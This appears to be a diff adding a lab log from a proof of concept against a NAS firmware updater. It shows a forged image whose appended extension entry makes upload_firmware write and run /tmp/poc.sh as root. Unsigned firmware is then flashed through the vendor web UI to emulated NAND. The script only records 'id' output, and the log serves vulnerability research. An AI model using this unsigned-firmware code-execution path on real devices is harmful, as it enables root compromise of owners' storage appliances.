@@ -1,0 +1,93 @@
+=== D. same forged image with an appended extension entry (/tmp/poc.sh, chmod 755, execute=1) ===
+### D_run
+$ upload_firmware -D -n firmware
+--- exit code: 0
+[upload_firmware.c:784] one percentage bar => 0
+[upload_firmware.c:116] open file /usr/local/upload/firmware
+[upload_firmware.c:1762] Compare magic num status = 1
+[upload_firmware.c:473] CH off 1 = 128
+[upload_firmware.c:474] CH len 1 = 2630616
+[upload_firmware.c:475] CH off 2 = 2630744
+[upload_firmware.c:476] CH len 2 = 1750440
+[upload_firmware.c:477] CH off 3 = 4381184
+[upload_firmware.c:478] CH len 3 = 40695808
+[upload_firmware.c:479] CH off 4 = 45076992
+[upload_firmware.c:480] CH len 4 = 9600
+[upload_firmware.c:481] CH checksum 1 = 2AE8A73
+[upload_firmware.c:482] CH checksum 2 = 8CC78DE0
+[upload_firmware.c:483] CH checksum 3 = 26CF000
+[upload_firmware.c:484] CH checksum 4 = 12BCD038
+[upload_firmware.c:485] Next_offset = 2AFF780
+[upload_firmware.c:493] calculate checksum_1 = 2AE8A73
+[upload_firmware.c:494] calculate checksum_2 = 8CC78DE0
+[upload_firmware.c:495] calculate checksum_3 = 26CF000
+[upload_firmware.c:496] calculate checksum_4 = 12BCD038
+[upload_firmware.c:267] OK: id the the same
+[upload_firmware.c:524] write kernel ok!
+[upload_firmware.c:541] write ramdisk ok!
+[upload_firmware.c:557] write image.cfs ok!
+[upload_firmware.c:573] write default.tar.gz ok!
+[upload_firmware.c:350] ==========================================================
+[upload_firmware.c:351] Directory: /tmp
+[upload_firmware.c:352] File Name: poc.sh
+[upload_firmware.c:353] EX chmod   = 755
+[upload_firmware.c:354] EX execute   = 1
+[upload_firmware.c:355] EX offset   = 0x02aff7e0
+[upload_firmware.c:356] EX len      = 208
+[upload_firmware.c:357] EX checksum = 0x57717a04
+[upload_firmware.c:358] Next_offset = 0x00000000
+[upload_firmware.c:362] checksum = 57717A04
+[upload_firmware.c:386] Have Internal Disk
+[upload_firmware.c:400] /tmp exist
+[upload_firmware.c:410] create /tmp/poc.sh
+[upload_firmware.c:418] chmod 755 /tmp/poc.sh
+[upload_firmware.c:426] execute /tmp/poc.sh
+[upload_firmware.c:588] upload moudle ok!
+[upload_firmware.c:1862] verify firmware start status = 3
+[upload_firmware.c:1440] -->1 totalRead 2621440 pHeader->len_1 2630616 remainder read size 9176 
+[upload_firmware.c:784] one percentage bar => 91
+[upload_firmware.c:1440] -->1 totalRead 1703936 pHeader->len_1 1750440 remainder read size 46504 
+[upload_firmware.c:784] one percentage bar => 93
+[upload_firmware.c:1440] -->1 totalRead 40632320 pHeader->len_1 40695808 remainder read size 63488 
+[upload_firmware.c:784] one percentage bar => 99
+[upload_firmware.c:1881] verify firmware finish status = 3
+mount: unknown filesystem type 'jffs2'
+umount: /mnt/mydlink: not mounted
+[upload_firmware.c:784] one percentage bar => 100
+[upload_firmware.c:2240] update firmware success
+magic num: 55 aa 33 32 30 52 65 73 63 75 72 65 
+magic num: 44 4e 53 33 32 30 4c 00 55 aa 00 08 
+
+#!/bin/sh
+# This file is carried inside the forged firmware image and started by upload_firmware.
+id > /tmp/poc_proof.txt 2>&1
+echo "started by: upload_firmware (uid $(id -u)) as $0" >> /tmp/poc_proof.txt
+uid=0(root) gid=0(root)
+started by: upload_firmware (uid 0) as /tmp/poc.sh
+
+
+=== phase 'web': run_vm.py drives the vendor web UI over http://127.0.0.1:46803 (host) -> 192.168.0.32:80 ===
+02:58:40+08:00 login: {'status': 302, 'location': 'http://192.168.0.32/web/home.html?v=5946462', 'set_cookie': 'sessionid=caa5c9e7c980e668ce954f875ed48e471d5da187; path=/', 'body': ''}
+02:58:49+08:00 init_upload: {'status': 200, 'body': 'success'}
+03:00:02+08:00 upload: {'status': 200, 'seconds': 73.3, 'body': "<script>location.href='/web/system_mgr/firmware_result.html'</script>"}
+03:00:04+08:00 web phase done: {'status': 200, 'body': '4'}
+
+=== BEGIN guest_web ===
+# updater started by the CGI: still running after 0s: '' (empty = finished)
+    ...        (4 lines omitted)
+upload firmware value = 100
+upload firmware verify success
+16:58:56 flash_eraseall /dev/mtd1 -> erased /lab/nand/mtd1
+16:58:56 flash_eraseall /dev/mtd2 -> erased /lab/nand/mtd2
+16:58:56 flash_eraseall /dev/mtd3 -> erased /lab/nand/mtd3
+16:58:56 nandwrite /dev/mtd1 /usr/local/upload/uImage : 2630616 bytes md5=7d7a9bc5ad7f1a347b2f929f6daf56cb uImage-name='GLM-POC unsigned firmware'
+16:58:57 nandwrite /dev/mtd2 /usr/local/upload/uRamdisk : 1750440 bytes md5=355bd5c0baa3a14d9d81f062c0e1c4b3 uImage-name='Ramdisk'
+16:58:59 nandwrite /dev/mtd3 /usr/local/upload/image.cfs : 40695808 bytes md5=e781d67ad38b1fe189aa30979cf348bb uImage-name=''
+(+ 346 nanddump read-back calls: 16:59:0 ... 131072, ..., 17:00:02 nanddump /dev/mtd3 -s 40632320 -l 63488 -> /usr/local/upload/aaa : rc=0 size=63488)
+-rw-r--r--    1 root     root       2630616 Dec 28 16:58 /lab/nand/mtd1
+-rw-r--r--    1 root     root       1750440 Dec 28 16:58 /lab/nand/mtd2
+-rw-r--r--    1 root     root      40695808 Dec 28 16:58 /lab/nand/mtd3
+7d7a9bc5ad7f1a347b2f929f6daf56cb  /lab/nand/mtd1
+355bd5c0baa3a14d9d81f062c0e1c4b3  /lab/nand/mtd2
+e781d67ad38b1fe189aa30979cf348bb  /lab/nand/mtd3
+--- kernel uImage name now inside the staged NAND partition mtd1: 'GLM-POC unsigned firmware'
